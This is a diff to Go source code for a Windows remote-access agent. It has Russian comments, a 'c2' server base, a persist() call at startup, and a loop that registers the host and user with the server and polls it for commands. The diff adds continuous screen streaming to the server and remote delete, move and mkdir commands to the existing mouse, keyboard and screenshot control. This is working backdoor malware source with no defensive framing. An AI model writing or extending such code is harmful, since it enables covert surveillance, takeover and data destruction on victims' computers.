@@ -12,7 +12,10 @@ import (
 	"os"
 	"os/exec"
 	"path/filepath"
+	"sort"
 	"strings"
+	"sync"
+	"sync/atomic"
 	"syscall"
 	"time"
 	"unsafe"
@@ -55,6 +58,28 @@ type fileEnt struct {
 	Size  int64  `json:"size"`
 	Mtime int64  `json:"mtime"`
 }
+
+var (
+	idMu sync.RWMutex
+	id   string
+)
+
+func getID() string {
+	idMu.RLock()
+	defer idMu.RUnlock()
+	return id
+}
+
+func setID(v string) {
+	idMu.Lock()
+	id = v
+	idMu.Unlock()
+}
+
+var (
+	streamOn    atomic.Bool
+	streamScale atomic.Int32
+)
 
 func base() string { return strings.TrimRight(c2, "/") }
 
@@ -106,18 +131,21 @@ var (
 	user32 = syscall.NewLazyDLL("user32.dll")
 	gdi32  = syscall.NewLazyDLL("gdi32.dll")
 
-	procGetDC            = user32.NewProc("GetDC")
-	procReleaseDC        = user32.NewProc("ReleaseDC")
-	procGetSystemMetrics = user32.NewProc("GetSystemMetrics")
-	procSetCursorPos     = user32.NewProc("SetCursorPos")
-	procMouseEvent       = user32.NewProc("mouse_event")
-	procKeybdEvent       = user32.NewProc("keybd_event")
-	procVkKeyScanW       = user32.NewProc("VkKeyScanW")
+	procSetProcessDPIAware = user32.NewProc("SetProcessDPIAware")
+	procGetDC              = user32.NewProc("GetDC")
+	procReleaseDC          = user32.NewProc("ReleaseDC")
+	procGetSystemMetrics   = user32.NewProc("GetSystemMetrics")
+	procSetCursorPos       = user32.NewProc("SetCursorPos")
+	procMouseEvent         = user32.NewProc("mouse_event")
+	procKeybdEvent         = user32.NewProc("keybd_event")
+	procVkKeyScanW         = user32.NewProc("VkKeyScanW")
 
 	procCreateCompatibleDC     = gdi32.NewProc("CreateCompatibleDC")
 	procCreateCompatibleBitmap = gdi32.NewProc("CreateCompatibleBitmap")
 	procSelectObject           = gdi32.NewProc("SelectObject")
-	procBitBlt                 = gdi32.NewProc("BitBlt")
+	procStretchBlt             = gdi32.NewProc("StretchBlt")
+	procSetStretchBltMode      = gdi32.NewProc("SetStretchBltMode")
+	procSetBrushOrgEx          = gdi32.NewProc("SetBrushOrgEx")
 	procGetDIBits              = gdi32.NewProc("GetDIBits")
 	procDeleteObject           = gdi32.NewProc("DeleteObject")
 	procDeleteDC               = gdi32.NewProc("DeleteDC")
@@ -143,37 +171,22 @@ func screen() (int, int) {
 	return int(w), int(h)
 }
 
+// grab снимает экран и сразу уменьшает его силами GDI (StretchBlt),
+// а не по-пиксельным циклом в Go.
 func grab(scale int) ([]byte, error) {
 	if scale < 1 {
 		scale = 1
 	}
 	w, h := screen()
-	if w == 0 || h == 0 {
+	if w < 2 || h < 2 {
 		return nil, fmt.Errorf("нет дисплея")
 	}
+
 	hdc, _, _ := procGetDC.Call(0)
 	if hdc == 0 {
 		return nil, fmt.Errorf("нет dc")
 	}
 	defer procReleaseDC.Call(0, hdc)
-	mdc, _, _ := procCreateCompatibleDC.Call(hdc)
-	if mdc == 0 {
-		return nil, fmt.Errorf("нет mdc")
-	}
-	defer procDeleteDC.Call(mdc)
-	bmp, _, _ := procCreateCompatibleBitmap.Call(hdc, uintptr(w), uintptr(h))
-	if bmp == 0 {
-		return nil, fmt.Errorf("нет bmp")
-	}
-	defer procDeleteObject.Call(bmp)
-	procSelectObject.Call(mdc, bmp)
-	procBitBlt.Call(mdc, 0, 0, uintptr(w), uintptr(h), hdc, 0, 0, 0x00CC0020)
-
-	hdr := bmiHeader{Size: 40, Width: int32(w), Height: -int32(h), Planes: 1, BitCount: 32}
-	raw := make([]byte, w*h*4)
-	if ok, _, _ := procGetDIBits.Call(mdc, bmp, 0, uintptr(h), uintptr(unsafe.Pointer(&raw[0])), uintptr(unsafe.Pointer(&hdr)), 0); ok == 0 {
-		return nil, fmt.Errorf("GetDIBits failed")
-	}
 
 	ow, oh := w/scale, h/scale
 	if ow < 1 {
@@ -182,22 +195,81 @@ func grab(scale int) ([]byte, error) {
 	if oh < 1 {
 		oh = 1
 	}
+
+	mdc, _, _ := procCreateCompatibleDC.Call(hdc)
+	if mdc == 0 {
+		return nil, fmt.Errorf("нет mdc")
+	}
+	defer procDeleteDC.Call(mdc)
+
+	bmp, _, _ := procCreateCompatibleBitmap.Call(hdc, uintptr(ow), uintptr(oh))
+	if bmp == 0 {
+		return nil, fmt.Errorf("нет bmp")
+	}
+	defer procDeleteObject.Call(bmp)
+
+	old, _, _ := procSelectObject.Call(mdc, bmp)
+
+	procSetStretchBltMode.Call(mdc, 4) // HALFTONE
+	procSetBrushOrgEx.Call(mdc, 0, 0, 0)
+
+	// SRCCOPY | CAPTUREBLT
+	if ok, _, _ := procStretchBlt.Call(mdc, 0, 0, uintptr(ow), uintptr(oh), hdc, 0, 0, uintptr(w), uintptr(h), 0x40CC0020); ok == 0 {
+		return nil, fmt.Errorf("stretchblt failed")
+	}
+
+	// GetDIBits требует, чтобы битмап НЕ был выбран в DC.
+	if old != 0 {
+		procSelectObject.Call(mdc, old)
+	}
+
+	hdr := bmiHeader{Size: 40, Width: int32(ow), Height: -int32(oh), Planes: 1, BitCount: 32}
+	raw := make([]byte, ow*oh*4)
+	if ok, _, _ := procGetDIBits.Call(mdc, bmp, 0, uintptr(oh), uintptr(unsafe.Pointer(&raw[0])), uintptr(unsafe.Pointer(&hdr)), 0); ok == 0 {
+		return nil, fmt.Errorf("GetDIBits failed")
+	}
+
 	img := image.NewRGBA(image.Rect(0, 0, ow, oh))
 	for y := 0; y < oh; y++ {
+		s := y * ow * 4
+		d := y * img.Stride
 		for x := 0; x < ow; x++ {
-			i := ((y*scale)*w + x*scale) * 4
-			j := y*img.Stride + x*4
-			img.Pix[j] = raw[i+2]
-			img.Pix[j+1] = raw[i+1]
-			img.Pix[j+2] = raw[i]
-			img.Pix[j+3] = 255
+			img.Pix[d] = raw[s+2]
+			img.Pix[d+1] = raw[s+1]
+			img.Pix[d+2] = raw[s]
+			img.Pix[d+3] = 255
+			s += 4
+			d += 4
 		}
 	}
+
 	var out bytes.Buffer
-	if err := jpeg.Encode(&out, img, &jpeg.Options{Quality: 60}); err != nil {
+	if err := jpeg.Encode(&out, img, &jpeg.Options{Quality: 62}); err != nil {
 		return nil, err
 	}
 	return out.Bytes(), nil
+}
+
+func captureLoop() {
+	for {
+		if !streamOn.Load() {
+			time.Sleep(150 * time.Millisecond)
+			continue
+		}
+		cur := getID()
+		if cur == "" {
+			time.Sleep(150 * time.Millisecond)
+			continue
+		}
+		sc := int(streamScale.Load())
+		if sc < 1 {
+			sc = 2
+		}
+		if buf, err := grab(sc); err == nil && len(buf) > 0 {
+			postRaw("/api/agent/frame", buf, map[string]string{"x-id": cur})
+		}
+		time.Sleep(55 * time.Millisecond)
+	}
 }
 
 func moveTo(x, y int) { procSetCursorPos.Call(uintptr(x), uintptr(y)) }
@@ -287,6 +359,12 @@ func ls(dir string) ([]fileEnt, error) {
 		}
 		out = append(out, fileEnt{Name: e.Name(), Dir: e.IsDir(), Size: info.Size(), Mtime: info.ModTime().UnixMilli()})
 	}
+	sort.SliceStable(out, func(i, j int) bool {
+		if out[i].Dir != out[j].Dir {
+			return out[i].Dir
+		}
+		return strings.ToLower(out[i].Name) < strings.ToLower(out[j].Name)
+	})
 	return out, nil
 }
 
@@ -356,6 +434,25 @@ func handle(c cmd) {
 				data = fmt.Sprintf("записано %d б", len(b))
 			}
 		}
+	case "rm":
+		err = os.RemoveAll(c.Arg)
+		if err == nil {
+			data = "удалено"
+		}
+	case "mv":
+		if strings.TrimSpace(c.Data) == "" {
+			err = fmt.Errorf("нет пути назначения")
+			break
+		}
+		err = os.Rename(c.Arg, c.Data)
+		if err == nil {
+			data = "переименовано"
+		}
+	case "mkdir":
+		err = os.MkdirAll(c.Arg, 0o755)
+		if err == nil {
+			data = "создано"
+		}
 	case "shot":
 		var b []byte
 		b, err = grab(2)
@@ -385,23 +482,23 @@ func handle(c cmd) {
 	}
 
 	if err != nil {
-		post("/api/agent/result", map[string]any{"id": id, "cid": c.CID, "ok": false, "data": err.Error()})
+		post("/api/agent/result", map[string]any{"id": getID(), "cid": c.CID, "ok": false, "data": err.Error()})
 		return
 	}
-	post("/api/agent/result", map[string]any{"id": id, "cid": c.CID, "ok": true, "data": data})
+	post("/api/agent/result", map[string]any{"id": getID(), "cid": c.CID, "ok": true, "data": data})
 }
 
-var id string
-
 func main() {
+	procSetProcessDPIAware.Call()
 	persist()
+	go captureLoop()
 
 	for {
 		host, _ := os.Hostname()
 		osName := "windows " + os.Getenv("PROCESSOR_ARCHITECTURE")
 		user := os.Getenv("USERNAME")
 		res, err := post("/api/agent/register", map[string]any{
-			"id": id, "host": host, "os": osName, "user": user, "tag": tag, "build": build,
+			"id": getID(), "host": host, "os": osName, "user": user, "tag": tag, "build": build,
 		})
 		if err != nil {
 			time.Sleep(5 * time.Second)
@@ -413,12 +510,12 @@ func main() {
 			time.Sleep(5 * time.Second)
 			continue
 		}
-		id = reg.ID
+		setID(reg.ID)
 
-		lastFrame := time.Time{}
 		for {
-			res, err := post("/api/agent/poll", map[string]any{"id": id, "tag": tag})
+			res, err := post("/api/agent/poll", map[string]any{"id": getID(), "tag": tag})
 			if err != nil {
+				streamOn.Store(false)
 				time.Sleep(2 * time.Second)
 				continue
 			}
@@ -429,22 +526,17 @@ func main() {
 			for _, c := range pr.Commands {
 				handle(c)
 			}
+			streamOn.Store(pr.Stream)
+			if pr.Scale > 0 {
+				streamScale.Store(int32(pr.Scale))
+			}
 			if pr.Stream {
-				scale := pr.Scale
-				if scale < 1 {
-					scale = 2
-				}
-				if time.Since(lastFrame) > 220*time.Millisecond {
-					if buf, err := grab(scale); err == nil {
-						postRaw("/api/agent/frame", buf, map[string]string{"x-id": id})
-					}
-					lastFrame = time.Now()
-				}
-				time.Sleep(60 * time.Millisecond)
+				time.Sleep(40 * time.Millisecond)
 			} else {
-				time.Sleep(400 * time.Millisecond)
+				time.Sleep(250 * time.Millisecond)
 			}
 		}
+		streamOn.Store(false)
 		time.Sleep(2 * time.Second)
 	}
 }
